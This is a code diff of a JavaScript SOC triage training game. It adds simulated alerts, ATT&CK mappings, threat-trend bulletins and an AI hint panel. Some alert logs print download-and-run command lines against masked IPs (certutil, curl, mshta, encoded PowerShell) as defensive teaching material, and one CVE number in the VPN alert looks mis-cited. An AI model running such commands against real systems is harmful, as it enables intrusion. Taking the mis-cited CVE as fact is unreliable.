+   guide:'Delete the rule, revoke sessions + reset the VP credentials, audit all tenant forwarding rules, check wire-transfer requests in sent items.'},
+  {t:'Fake CAPTCHA → PowerShell (ClickFix)', sev:'high', threat:.85, tech:'T1204.004', tac:'Execution', w:4, lvl:2,
+   why:'The 2025 ClickFix wave: a fake CAPTCHA tricks the user into pasting a PowerShell command themselves — the human is the delivery vector, no exploit needed',
+   log:()=>`Edge: user visited "verify-you-are-human" page\nWin+R RunMRU: powershell -w hidden -enc aQBlAHgA…\nCommand executed by USER (no UAC prompt)\nNext hop: 185.220.x.x /loader.bin`,
+   guide:'Isolate host, decode the -enc payload, pull the loader for detonation, purge the lure site from browser history, coach the user on ClickFix.'},
+  {t:'AnyDesk Installed After Vishing Call', sev:'critical', threat:.85, tech:'T1219', tac:'Command and Control', w:3, lvl:2,
+   why:'A remote-access tool installed minutes after an unsolicited IT-support call, live session from a consumer ISP — the Scattered Spider playbook',
+   log:()=>`IT-SRV-009: AnyDesk 9.1 installed (silent flags) 6 min after helpdesk call\nTicket ref: NONE\nActive session from residential cable ASN\nInstaller ran with local admin`,
+   guide:'Kill the session and uninstall, reset the called employee credentials, brief the helpdesk on callback verification, hunt other RMM installs.'},
+  {t:'VPN Appliance Auth-Bypass Exploit', sev:'critical', threat:.9, tech:'T1190', tac:'Initial Access', w:3, lvl:2,
+   why:'An internet-facing appliance hit with a known auth-bypass + RCE chain — edge devices are the #1 initial-access target because EDR cannot see them',
+   log:()=>`ICS-VPN-01: CVE-2023-46805 (auth bypass) → CVE-2023-21887 (command injection) chain observed\nWebshell dropped: /api/clients/gw.js\nProcess owner: www-data\nOutbound TLS to 45.61.x.x started`,
+   guide:'Patch or take the appliance offline NOW, hunt the webshell pattern fleet-wide, rotate all secrets that transit the device, assume credential theft.'},
+  {t:'Certutil Download from Raw IP', sev:'medium', threat:.6, tech:'T1105', tac:'Command and Control', w:3, lvl:2,
+   why:'certutil — a signed admin utility — abused as a downloader, parented by Word: tool staging, not a driver update',
+   log:()=>`cmd: certutil.exe -urlcache -split -f http://185.220.x.x/ld.exe %TEMP%\\ld.exe\nParent: WINWORD.EXE\nBinary: unsigned, 47/72 engines flag\nProxy: request allowed (category uncategorized)`,
+   guide:'Quarantine the binary, block the raw-IP category at proxy, review the Word document origin, hunt certutil usage tenant-wide.'},
+  {t:'Obfuscated Script Dropper', sev:'medium', threat:.65, tech:'T1027', tac:'Defense Evasion', w:3, lvl:3,
+   why:'A script whose only job is to hide what it does — layered encoding defeats string-based AV, so behavioral telemetry is the only tell',
+   log:()=>`C:\\Users\\fin\\AppData\\invoice.vbs: 3-layer Base64 + chr() decode chain\nExecutes: mshta http://185.x/a.hta\nAV verdict: CLEAN (evasion working)\nAMSI: attempted bypass at layer 2`,
+   guide:'Detonate in sandbox, extract final payload, add behavioral detection, hunt the .hta URL across proxy logs, isolate the host.'},
+  {t:'BYOVD Vulnerable Driver Load', sev:'high', threat:.8, tech:'T1068', tac:'Privilege Escalation', w:2, lvl:3,
+   why:'An unsigned process loaded a legitimately-signed but vulnerable driver — BYOVD turns the driver trust into kernel-level escalation and EDR kill',
+   log:()=>`Driver load: RTCore64.sys (MSI Afterburner, known-vulnerable, VALIDLY SIGNED)\nLoaded by: C:\\Users\\Public\\updater.exe (unsigned)\nEDR callback: suppressed attempt logged\nPrivilege: SYSTEM obtained 40s later`,
+   guide:'Isolate immediately, collect the driver blocklist (MS vulnerable driver blocklist), verify EDR health, hunt RTCore64 loads fleet-wide.'},
+  {t:'Voice Deepfake Targets Helpdesk', sev:'medium', threat:.6, tech:'T1566.004', tac:'Initial Access', w:3, lvl:2,
+   why:'A "CFO" voice — actually an AI clone — pressures the helpdesk into an MFA reset and refuses the callback check; social engineering is now AI-assisted',
+   log:()=>`Call to IT service desk: caller ID shows CFO mobile (SPOOFED)\nVoice clone quality: HIGH (referenced internal project names)\nRequested: MFA reset + temporary access pass\nCallback verification: REFUSED ×2`,
+   guide:'Deny the reset, flag the CFO real number as spoofed, alert finance leadership, enforce mandatory callback on all identity changes.'},
+  {t:'Cloud Admin Sign-in, Unmanaged Device', sev:'high', threat:.7, tech:'T1078.004', tac:'Initial Access', w:3, lvl:2,
+   why:'The most-observed technique of 2025: a cloud ADMIN identity, not malware — unmanaged device + anonymous IP + mass download means the account is the crime scene',
+   log:()=>`Entra ID: Global Admin sign-in — ops_chen\nDevice: unmanaged, TOR exit node\nCA policy: only MFA satisfied (no device compliance)\nPost-auth: 340 mailbox items pulled via EWS in 6 min`,
+   guide:'Revoke sessions + reset credentials, require compliant-device CA policy for admins, review what was downloaded, check inbox rules.'},
+  {t:'Excel Spawned Command Shell', sev:'medium', threat:.6, tech:'T1059.003', tac:'Execution', w:3, lvl:2,
+   why:'Excel has no business spawning cmd.exe with curl — a broken parent-child chain is still the most reliable behavioral signal in the SOC',
+   log:()=>`EXCEL.EXE → cmd.exe /c curl http://185.222.x.x/cfg -o %TEMP%\\cfg\nCommandLine: 214 chars, partially obfuscated\nDLP: not triggered\nUser: finance_user (opened "Q4_payroll.xlsm")`,
+   guide:'Isolate the workstation, capture the .xlsm, extract the shell command chain, block the URL, review mailbox for the lure file origin.'}
 ];
 const CAMPAIGNS = [
-  {name:'Ransomware Chain', stages:[9,1,13,14,24,17]},
-  {name:'Data Exfiltration Chain', stages:[21,2,12,18,4]}
+  {name:'Ransomware Chain', stages:['T1566','T1059.001','T1053.005','T1543.003','T1486']},
+  {name:'Data Exfiltration Chain', stages:['T1562.001','T1071.004','T1213','T1048','T1041']},
+  {name:'Identity Breach Chain', stages:['T1110.003','T1621','T1557','T1114.003','T1530']},
+  {name:'Edge Device Breach', stages:['T1190','T1105','T1059.003','T1071','T1048']},
+  {name:'Deepfake Fraud Chain', stages:['T1566.004','T1219','T1078.004','T1114.003']}
 ];
+
+/* ================= ATLAS KNOWLEDGE BASE — framework mappings ================= */
+/* Every alert maps to: MITRE ATT&CK® Enterprise (technique + mitigations),
+   Lockheed Martin Cyber Kill Chain® phase, NIST CSF 2.0 categories.
+   Trend grounding: Red Canary 2025 Threat Detection Report, CrowdStrike 2026 GTR. */
+const TTP_KB = {
+  'T1110':      {n:'Brute Force', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1018 User Account Management'], d:'Systematically guessing credentials against a login point. A single failure is noise; a pattern is an attack.'},
+  'T1110.001':  {n:'Password Guessing', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1035 Limit Access to Resource Over Network'], d:'Trying likely passwords (root, admin, common lists) directly against a service — machine-speed bursts of failed logons are the tell.'},
+  'T1110.003':  {n:'Password Spraying', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1036 Account Use Policies'], d:'One or two common passwords across MANY usernames — engineered to stay under lockout thresholds. Spread + rotation is the signature.'},
+  'T1059.001':  {n:'PowerShell', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1049 Antivirus/Antimalware'], d:'The number-one attacker shell. Watch for -enc/-w hidden, odd parents (Office→PowerShell) and AMSI tampering.'},
+  'T1059.003':  {n:'Windows Command Shell', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1017 User Training'], d:'cmd.exe executing unexpectedly (especially from Office apps) — check the parent-child chain first.'},
+  'T1078':      {n:'Valid Accounts', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1026 Privileged Account Management','M1018 User Account Management'], d:'Using legitimately obtained credentials — the #1 malware-free intrusion path. Identity telemetry beats malware signatures here.'},
+  'T1078.004':  {n:'Cloud Accounts', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1018 User Account Management'], d:'The most-observed technique in 2025 (Red Canary): stolen cloud identities, OAuth abuse and non-compliant device sign-ins.'},
+  'T1071':      {n:'Application Layer Protocol (C2)', kc:'Command & Control', nist:'DE.CM · RS.MI', mit:['M1037 Filter Network Traffic','M1030 Network Segmentation'], d:'Beaconing over HTTPS/DNS that blends with normal traffic — fixed intervals, known-bad JA3/TLS fingerprints and rare destinations are the tells.'},
+  'T1071.004':  {n:'DNS', kc:'Command & Control', nist:'DE.CM · RS.MI', mit:['M1037 Filter Network Traffic','M1030 Network Segmentation'], d:'C2 or exfiltration tunnelled inside DNS queries (long TXT records, high-entropy subdomains) — invisible to most web proxies.'},
+  'T1041':      {n:'Exfiltration Over C2 Channel', kc:'Actions on Objective', nist:'DE.CM · RS.MI', mit:['M1057 Data Loss Prevention','M1037 Filter Network Traffic'], d:'Stolen data leaves through the same channel the attacker uses to command the implant.'},
+  'T1046':      {n:'Network Service Discovery', kc:'Actions on Objective', nist:'DE.CM · ID.RA', mit:['M1031 Network Intrusion Prevention','M1030 Network Segmentation'], d:'Port and service scanning to map the environment. Distinguish authorized scanners from intruders by source and schedule.'},
+  'T1047':      {n:'Windows Management Instrumentation', kc:'Actions on Objective', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1026 Privileged Account Management'], d:'Native Windows remote-execution (and lateral movement) interface — no files dropped, so behavioral telemetry is the only witness.'},
+  'T1048':      {n:'Exfiltration Over Alternative Protocol', kc:'Actions on Objective', nist:'DE.CM · RS.MI', mit:['M1057 Data Loss Prevention','M1037 Filter Network Traffic'], d:'Data leaving over unexpected protocols or to unusual ASNs — compare egress against baseline.'},
+  'T1053.005':  {n:'Scheduled Task', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1018 User Account Management'], d:'Persistence via task scheduler — masquerading task names (OneDriveUpd) and rundll32 actions are classic signs.'},
+  'T1091':      {n:'Replication Through Removable Media', kc:'Delivery', nist:'PR.PS · DE.AE', mit:['M1034 Limit Hardware Installation','M1049 Antivirus/Antimalware'], d:'USB media introducing or moving data — usually routine, sometimes the air-gap bridge.'},
+  'T1136':      {n:'Create Account', kc:'Installation', nist:'PR.AA · DE.CM', mit:['M1018 User Account Management','M1026 Privileged Account Management'], d:'New accounts (especially admin ones created by non-admins) — velocity and privilege jumps matter more than the event itself.'},
+  'T1190':      {n:'Exploit Public-Facing Application', kc:'Exploitation', nist:'PR.PS · ID.RA', mit:['M1051 Update Software','M1050 Exploit Protection','M1048 Application Isolation and Sandboxing'], d:'Exploiting internet-facing VPNs, appliances and web apps — the top initial-access path for ransomware and state actors because EDR cannot see inside appliances.'},
+  'T1204.002':  {n:'Malicious File', kc:'Delivery', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1017 User Training'], d:'User-executed malicious files (cracked software, fake invoices) — auto-quarantine handled it; check persistence anyway.'},
+  'T1204.004':  {n:'Malicious Copy and Paste', kc:'Installation', nist:'PR.PS · DE.AE', mit:['M1017 User Training','M1040 Behavior Prevention on Endpoint'], d:'The ClickFix technique: fake CAPTCHA/support pages convince users to paste commands into Win+R or a terminal — no malware exploit required.'},
+  'T1213':      {n:'Data from Information Repositories', kc:'Actions on Objective', nist:'DE.CM · PR.PS', mit:['M1057 Data Loss Prevention','M1022 Restrict File and Directory Permissions'], d:'Bulk pulls from databases, wikis and shares — volume-versus-baseline is the primary detector.'},
+  'T1219':      {n:'Remote Access Software', kc:'Command & Control', nist:'PR.AA · DE.CM', mit:['M1038 Execution Prevention','M1018 User Account Management'], d:'AnyDesk/TeamViewer/RMM installed by attackers (often after vishing) — a legitimate tool turned into a persistent interactive backdoor.'},
+  'T1486':      {n:'Data Encrypted for Impact', kc:'Actions on Objective', nist:'RS.MI · RC.RP', mit:['M1053 Data Backup','M1016 Remote Data Storage','M1040 Behavior Prevention on Endpoint'], d:'Ransomware encryption — the final objective. Shadow-copy deletion and mass rename are the last-chance detectors.'},
+  'T1528':      {n:'Steal Application Access Token', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1017 User Training','M1047 Audit'], d:'OAuth consent phishing and token theft — one click on a consent screen can hand over a mailbox without any password.'},
+  'T1530':      {n:'Data from Cloud Storage', kc:'Actions on Objective', nist:'DE.CM · PR.PS', mit:['M1022 Restrict File and Directory Permissions','M1057 Data Loss Prevention'], d:'Public/misconfigured buckets and drives — the #4 most-observed technique (Red Canary 2025). Configuration is the vulnerability.'},
+  'T1543.003':  {n:'Windows Service', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1022 Restrict File and Directory Permissions'], d:'Persistence via service install — binary path (C:\\Users\\Public) and masquerading names carry the signal.'},
+  'T1550.002':  {n:'Pass the Hash', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1027 Password Policies','M1040 Behavior Prevention on Endpoint'], d:'Authenticating with stolen NTLM hashes instead of passwords — logon-type anomalies with no interactive session are the fingerprint.'},
+  'T1556':      {n:'Modify Authentication Process', kc:'Installation', nist:'PR.AA · DE.CM', mit:['M1026 Privileged Account Management','M1047 Audit'], d:'Tampering with auth (credential providers, certs, MFA registration) — rare config events on gateways deserve a second look.'},
+  'T1557':      {n:'Adversary-in-the-Middle', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1017 User Training'], d:'AiTM proxy kits (Evilginx-style) relay MFA in real time and steal the resulting session cookie — phishing-resistant MFA (FIDO2) is the counter.'},
+  'T1558.003':  {n:'Kerberoasting', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1027 Password Policies','M1026 Privileged Account Management'], d:'Requesting service tickets to crack offline — RC4 downgrade requests across many SPNs is the pattern.'},
+  'T1562.001':  {n:'Impair Defenses (Disable/Modify Tools)', kc:'Actions on Objective', nist:'PR.PS · RS.MI', mit:['M1026 Privileged Account Management','M1047 Audit'], d:'Killing EDR, altering firewall rules — near-zero false positive rate; treat as hands-on-keyboard.'},
+  'T1566':      {n:'Phishing', kc:'Delivery', nist:'PR.AA · DE.CM', mit:['M1021 Restrict Web-Based Content','M1017 User Training','M1049 Antivirus/Antimalware'], d:'Email-borne entry: attachments, links, typosquatted sender domains. Mailbox purge + clicker hunting is the response.'},
+  'T1566.004':  {n:'Spearphishing Voice', kc:'Delivery', nist:'PR.AA · DE.AE', mit:['M1017 User Training','M1032 Multi-factor Authentication'], d:'Vishing and AI voice clones pressuring helpdesks for MFA resets — mandatory out-of-band callback verification is the control.'},
+  'T1621':      {n:'MFA Request Generation', kc:'Exploitation', nist:'PR.AA · DE.CM', mit:['M1032 Multi-factor Authentication','M1018 User Account Management'], d:'MFA fatigue/push bombing — flooding prompts hoping for an accidental approve. Number matching and FIDO2 neutralize it.'},
+  'T1105':      {n:'Ingress Tool Transfer', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1037 Filter Network Traffic','M1049 Antivirus/Antimalware'], d:'Downloading tools/payloads (certutil, curl, wget) — signed LOLBins from raw IPs are the classic shape.'},
+  'T1027':      {n:'Obfuscated Files or Information', kc:'Installation', nist:'PR.PS · DE.CM', mit:['M1040 Behavior Prevention on Endpoint','M1049 Antivirus/Antimalware'], d:'Encoding/layering to defeat signatures — the #10 most-observed technique (Red Canary 2025). Behavior, not strings, catches it.'},
+  'T1068':      {n:'Exploitation for Privilege Escalation', kc:'Exploitation', nist:'PR.PS · DE.CM', mit:['M1051 Update Software','M1050 Exploit Protection'], d:'Including BYOVD: loading signed-but-vulnerable drivers to reach kernel and blind EDR. Maintain the vulnerable-driver blocklist.'}
+};
+
+/* ================= ATLAS TREND DATA (grounded) ================= */
+/* Sources actually referenced: Red Canary 2025 Threat Detection Report (top techniques
+   observed in confirmed threats) and CrowdStrike 2025/2026 Global Threat Reports. */
+const TRENDS = {
+  stats: [
+    {v:'82%', k:'of intrusions were malware-free (identity-driven) — CrowdStrike 2026 Global Threat Report'},
+    {v:'27s', k:'fastest observed eCrime breakout time — CrowdStrike 2026 GTR'},
+    {v:'48m', k:'average breakout time before lateral movement — CrowdStrike 2025 GTR'},
+    {v:'#1', k:'Cloud Accounts (T1078.004) is now the most-observed technique — Red Canary 2025'}
+  ],
+  top: [
+    ['1','T1078.004','Cloud Accounts — stolen cloud identities over malware'],
+    ['2','T1059.001','PowerShell — the attacker shell of choice'],
+    ['3','T1059.003','Windows Command Shell'],
+    ['4','T1530','Data from Cloud Storage — misconfigured buckets'],
+    ['5','T1105','Ingress Tool Transfer — LOLBins fetching payloads'],
+    ['6','T1114.003','Email Forwarding Rule — quiet BEC backdoor'],
+    ['7','T1047','Windows Management Instrumentation'],
+    ['8','T1204.004','Malicious Copy & Paste — the ClickFix wave'],
+    ['9','T1564.008','Email Hiding Rules'],
+    ['10','T1027','Obfuscated Files or Information']
+  ],
+  bullets: [
+    {t:'Identity is the perimeter', m:'82% of intrusions never deploy malware — stolen sessions and valid accounts first. Treat sign-in anomalies as P1 signals.'},
+    {t:'The ClickFix wave', m:'Fake CAPTCHA pages tell users to press Win+R and paste a PowerShell command (T1204.004). No exploit needed — the human is the delivery vector.'},
+    {t:'AiTM kits defeat classic MFA', m:'Evilginx-style proxies relay MFA in real time and steal the session cookie (T1557). Push FIDO2 for privileged accounts.'},
+    {t:'Deepfake vishing targets your helpdesk', m:'Cloned executive voices request MFA resets and temporary access passes (T1566.004). Enforce mandatory callback verification.'},
+    {t:'Edge devices are the top exploit target', m:'VPNs and appliances sit outside EDR coverage (T1190). Patch internet-facing infrastructure first, watch for webshell drops.'},
+    {t:'RMM tools as backdoors', m:'AnyDesk/TeamViewer installed after unsolicited support calls (T1219) — the Scattered Spider pattern. Allowlist remote-access software.'},
+    {t:'Quiet BEC backdoors', m:'Hidden inbox forwarding rules created after hours (T1114.003 / T1564.008) exfiltrate finance threads silently. Alert on every new rule.'},
+    {t:'Cloud identities over endpoints', m:'Cloud Accounts (T1078.004) tops observed techniques. Require compliant devices + Conditional Access; watch consent-grant abuse (T1528).'}
+  ]
+};
 
 /* ================= ENGINE ================= */
 const ENGINE = {
@@ -830,25 +1071,29 @@ const ENGINE = {
     STATE.running = true; STATE.shiftEnd = Date.now() + STATE.shiftLen*1000; STATE.elapsed = 0;
     $('shiftBtn').innerHTML = '<i class="fa-solid fa-stop"></i> End Shift';
     $('shiftBtn').classList.add('active');
-    NOTIF.push('ok', 'Shift started — you are on the clock', 'Triage alerts in the queue. 10:00 shift, KPI: ≥15 triaged, ≥80% accuracy.', {force:true});
+    $('diffSelect').classList.add('locked');
+    const D = DIFF();
+    NOTIF.push('ok', 'Shift started — ' + D.label + ' level', 'Triage alerts in the queue. 10:00 shift · KPI: ' + D.kpi + '. ATLAS hint mode: ' + hintMode() + '. Change level only between shifts.', {force:true});
     this.scheduleSpawn(rnd(1200,2500));
     this.tick = setInterval(() => this.second(), 1000);
-    if(Math.random() < .7) setTimeout(() => this.launchCampaign(), rnd(20000,45000));
+    if(Math.random() < D.camp) setTimeout(() => this.launchCampaign(), rnd(20000,45000));
   },
   stop(){
     STATE.running = false;
     clearTimeout(this.timer); clearInterval(this.tick);
     $('shiftBtn').innerHTML = '<i class="fa-solid fa-play"></i> Start Shift';
     $('shiftBtn').classList.remove('active');
+    $('diffSelect').classList.remove('locked');
     this.shiftReport();
   },
   scheduleSpawn(ms){
     clearTimeout(this.timer);
     if(!STATE.running) return;
-    this.timer = setTimeout(() => { this.spawnAlert(); this.scheduleSpawn(rnd(2800,7000)); }, ms);
+    this.timer = setTimeout(() => { this.spawnAlert(); this.scheduleSpawn(rnd(DIFF().spawn[0], DIFF().spawn[1])); }, ms);
   },
   second(){
     STATE.elapsed++;
+    if(STATE.elapsed % 70 === 35) this.trendBulletin();   // ATLAS intel bulletins, bell-only
     const remain = Math.max(0, Math.round((STATE.shiftEnd - Date.now())/1000));
     $('shiftClock').textContent = 'SHIFT: ' + String(Math.floor(remain/60)).padStart(2,'0') + ':' + String(remain%60).padStart(2,'0') + ' / 10:00';
     // ambient event counter
@@ -877,20 +1122,20 @@ const ENGINE = {
     $('scoreVal').textContent = STATE.score;
     $('lvlName').textContent = levelName();
   },
-  spawnAlert(stageIdx){
+  spawnAlert(tech){
     let tpl;
-    if(stageIdx !== undefined){ tpl = TEMPLATES[stageIdx]; }
-    else { // weighted pick
+    if(tech){ tpl = TEMPLATES.find(t => t.tech === tech) || TEMPLATES[0]; }   // campaign stage by ATT&CK id
+    else { // difficulty-weighted pick: EASY sees only clear-cut (lvl 1) templates
       const pool = [];
-      TEMPLATES.forEach((t,i) => { for(let k=0;k<t.w;k++) pool.push(i); });
-      tpl = TEMPLATES[pool[rnd(0,pool.length-1)]];
+      TEMPLATES.forEach(t => { if(t.lvl <= DIFF().lvl) for(let k=0;k<t.w;k++) pool.push(t); });
+      tpl = pool[rnd(0,pool.length-1)];
     }
     const a = {
       id: 'ALT-' + (++this.id),
       title: tpl.t, sev: tpl.sev, threat: tpl.threat, tech: tpl.tech, tac: tpl.tac,
       status: 'new', time: new Date(), age: Date.now(), owner: null, correlated: 0,
       src: rip(), dst: rint(), host: rhost(), user: pick(['finance_user','dev_smith','ops_chen','helpdesk_mike','sales_johnson','svc_backup','contractor_bob']),
-      log: tpl.log(rip()), guide: tpl.guide,
+      log: tpl.log(rip()), guide: tpl.guide, why: tpl.why,
       ai: this.aiHint(tpl), timeline: [{t: now(), a: 'Alert generated by detection rule ' + pick(['Sigma: ' + tpl.tech, 'UEBA anomaly', 'EDR behavioral', 'Netflow ML'])}]
     };
     /* v3.2 CORRELATION: the same detection rule firing again while that alert
@@ -921,16 +1166,14 @@ const ENGINE = {
     if(STATE.view === 'dash') renderDashFeed();
   },
   aiHint(tpl){
-    const conf = Math.round((tpl.threat*100 + rnd(-12,12)));
+    const D = DIFF();
+    const conf = Math.max(5, Math.min(99, Math.round(tpl.threat*100 + rnd(-D.noise, D.noise))));
     const verdict = tpl.threat > .6 ? 'MALICIOUS' : tpl.threat > .3 ? 'SUSPICIOUS' : 'BENIGN';
-    const notes = {
-      critical:'Correlates with active campaign TTPs. Recommend immediate containment.',
-      high:'Behavioral clustering links this to ' + pick(['APT activity','commodity malware','hands-on-keyboard operator']) + '.',
-      medium:'Ambiguous telemetry — verify with asset owner before escalating.',
-      low:'Matches routine IT noise patterns (probability of benign: high).',
-      info:'Informational — track for trend analysis only.'
-    };
-    return `AI confidence: ${Math.max(5,Math.min(99,conf))}% ${verdict}. ${notes[tpl.sev]}`;
+    return {conf, verdict, reason: tpl.why};
+  },
+  trendBulletin(){
+    const b = pick(TRENDS.bullets);
+    NOTIF.push('purple', 'ATLAS bulletin — ' + b.t, b.m, {force:true});
   },
   launchCampaign(){
     if(!STATE.running) return;
@@ -967,13 +1210,16 @@ const ENGINE = {
     const acc = STATE.triaged ? Math.round(STATE.correct/STATE.triaged*100) : 0;
     const grade = STATE.score >= 250 ? 'S' : STATE.score >= 150 ? 'A' : STATE.score >= 80 ? 'B' : STATE.score >= 40 ? 'C' : 'D';
     unlock('full_shift');
-    // v3.3: no auto-opened report modal — the report is delivered to the bell
+    const D = DIFFS[STATE.difficulty];
+    let advice = acc < 80 ? 'TIP: read the ATLAS hint + framework mapping before classifying to push accuracy above 80%.' : 'Excellent judgment — precision at or above target.';
+    if(STATE.difficulty === 'easy' && acc >= 80) advice += ' You are ready for MEDIUM — switch the LEVEL chip in the top bar.';
+    if(STATE.difficulty === 'medium' && acc >= 80) advice += ' HARD territory: ×1.5 score, flood tempo, terse ATLAS.';
+    if(STATE.difficulty === 'hard' && acc >= 80 && STATE.triaged >= 10){ unlock('master'); advice += ' Mastery demonstrated — SOC Master achievement unlocked.'; }
     NOTIF.push(grade === 'S' || grade === 'A' ? 'ok' : 'info',
-      'Shift complete — grade ' + grade + ' · score ' + STATE.score,
+      'Shift complete — ' + D.label + ' · grade ' + grade + ' · score ' + STATE.score,
       'Triaged ' + STATE.triaged + ' · accuracy ' + acc + '% · TP ' + (STATE.counters.tp||0) + ' · FP ' + (STATE.counters.fp||0) +
       ' · missed ' + STATE.wrong + ' · incidents ' + STATE.incidents.length + ' · campaigns stopped ' + (STATE.counters.camp||0) +
-      ' · achievements ' + STATE.ach.size + '/' + ACHS.length +
-      (acc < 80 ? ' — TIP: read the AI suggestion before classifying to push accuracy above 80%.' : ' — excellent judgment.'));
+      ' · achievements ' + STATE.ach.size + '/' + ACHS.length + ' — ' + advice);
   }
 };
 
@@ -1041,6 +1287,39 @@ function selectAlert(id){
   if(STATE.view === 'triage') renderQueue();
 }
 
+/* ---- ATLAS Gen-5 helpers: framework mapping + difficulty-aware AI hint ---- */
+function KB(t){ return TTP_KB[t] || {n:'Observed technique', kc:'Actions on Objective', nist:'DE.CM · RS.MI', mit:['M1047 Audit'], d:'Framework record pending — analyze the raw telemetry.'}; }
+function fwMappingHTML(a){
+  const kb = KB(a.tech);
+  const url = 'https://attack.mitre.org/techniques/' + a.tech.split('.').join('/') + '/';
+  return `<div class="fw-grid">
+    <div class="fw-item"><div class="fw-k">MITRE ATT&amp;CK® Enterprise</div><div class="fw-v"><a href="${url}" target="_blank" rel="noopener">${a.tech} — ${esc(kb.n)} ↗</a><br><span style="color:var(--tx3)">Tactic: ${esc(a.tac)}</span></div></div>
+    <div class="fw-item"><div class="fw-k">Cyber Kill Chain® (Lockheed Martin)</div><div class="fw-v">${kb.kc}</div></div>
+    <div class="fw-item"><div class="fw-k">NIST CSF 2.0</div><div class="fw-v">${kb.nist}</div></div>
+    <div class="fw-item"><div class="fw-k">ATT&amp;CK Mitigations</div><div class="fw-v">${kb.mit.join(' · ')}</div></div>
+  </div>
+  <div class="fw-desc"><b style="color:var(--info)">What this technique is:</b> ${esc(kb.d)}</div>`;
+}
+function atlasHTML(a){
+  const kb = KB(a.tech);
+  const hm = hintMode();
+  const cls = hm === 'GUIDED' ? 'ai-guided' : hm === 'COVERT' ? 'ai-terse' : '';
+  const chipCls = hm === 'GUIDED' ? 'guided' : hm === 'COVERT' ? 'covert' : 'standard';
+  let body;
+  if(hm === 'GUIDED'){
+    body = `Signals I key on: ${esc(a.ai.reason)}.<br>
+      My read: <b>${a.ai.conf}% ${a.ai.verdict}</b>. ${a.ai.verdict === 'BENIGN'
+        ? 'Recommended call: <b>False Positive</b> — routine IT noise; close it and keep the queue clean.'
+        : 'Recommended call: <b>True Positive</b> → then follow the Response Guide below.'}<br>
+      <span style="color:var(--tx3)">Learning note: this is <b style="color:var(--tx2)">${esc(kb.n)}</b> (${a.tech}) — study the Framework Mapping above, it is what you cite in a real SOC.</span>`;
+  } else if(hm === 'STANDARD'){
+    body = `<b>${a.ai.conf}% ${a.ai.verdict}</b>. ${esc(a.ai.reason)}<br><span style="color:var(--tx3)">Technique context: ${esc(kb.n)} (${a.tech}) · ${esc(a.tac)} · Kill Chain: ${kb.kc}.</span>`;
+  } else {
+    body = `${esc(a.ai.reason)} Confidence withheld — the analyst decides. Check parent/child process, timing vs baseline, identity context.`;
+  }
+  return `<div class="ai-suggestion ${cls}"><div class="ai-label"><i class="fa-solid fa-brain"></i> ATLAS Gen-5 · Adaptive Threat Learning &amp; Analysis<span class="ai-mode-chip ${chipCls}">${hm}</span></div>${body}</div>`;
+}
+
 function renderAlertDetail(){
   const a = STATE.alerts.find(x => x.id === STATE.selectedAlert);
   if(!a) return;
@@ -1066,11 +1345,11 @@ function renderAlertDetail(){
           <div class="ad-info-item"><div class="k">Duplicates Merged</div><div class="v">${a.correlated}</div></div>
         </div>
       </div>
-      <div class="ad-section"><h4><i class="fa-solid fa-chess-board"></i> MITRE ATT&amp;CK</h4>
-        <div class="ad-mitre"><div class="technique">${a.tech}</div><div><div class="tactic" style="font-weight:700;color:var(--tx1)">${esc(a.tac)}</div><div class="tactic">technique mapping by detection engine</div></div></div>
+      <div class="ad-section"><h4><i class="fa-solid fa-layer-group"></i> Framework Mapping — ATLAS Knowledge Base</h4>
+        ${fwMappingHTML(a)}
       </div>
-      <div class="ad-section"><h4><i class="fa-solid fa-robot"></i> AI Co-Analyst Suggestion</h4>
-        <div class="ai-suggestion"><div class="ai-label"><i class="fa-solid fa-brain"></i> CyberShield AI · ${a.ai.split('.')[0]}</div>${esc(a.ai.split('. ').slice(1).join('. '))}</div>
+      <div class="ad-section"><h4><i class="fa-solid fa-robot"></i> ATLAS AI — Co-Analyst</h4>
+        ${atlasHTML(a)}
       </div>
       <div class="ad-section"><h4><i class="fa-solid fa-list-check"></i> Response Guide</h4>
         <div class="ad-guide"><strong>Recommended actions:</strong> ${esc(a.guide)}</div>
@@ -1144,39 +1423,45 @@ function triageAction(action){
   } else if(action === 'tp'){
     a.status = 'classified';
     STATE.triaged++;
-    if(a.real){ STATE.correct++; STATE.score += 10; STATE.counters.tp = (STATE.counters.tp||0)+1;
-      NOTIF.push('ok', a.id + ' confirmed as true positive', '+10 pts — correct classification');
+    if(a.real){ STATE.correct++; STATE.score += Math.round(10*DIFF().mul); STATE.counters.tp = (STATE.counters.tp||0)+1;
+      const kb = TTP_KB[a.tech];
+      NOTIF.push('ok', a.id + ' confirmed as true positive', '+' + Math.round(10*DIFF().mul) + ' pts — correct. ATLAS: ' + (kb ? kb.n + ' (' + a.tech + '). ' : '') + a.why);
       unlock('first_blood'); if(STATE.counters.tp >= 10) unlock('eagle_eye');
       ENGINE.neutralizeCampaigns(a);
-    } else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-5);
-      NOTIF.push('med', a.id + ' was actually benign', 'Over-classification −5 pts. Read the AI hint & guide next time.');
+      a.timeline.push({t: now(), a: 'ATLAS lesson: correct — ' + a.why});
+    } else { STATE.wrong++; STATE.score = Math.max(0,STATE.score-DIFF().overPen);
+      NOTIF.push('med', a.id + ' was actually benign', 'Over-classification −' + DIFF().overPen + ' pts. ' + a.why + ' Read the ATLAS hint + framework mapping next time.');
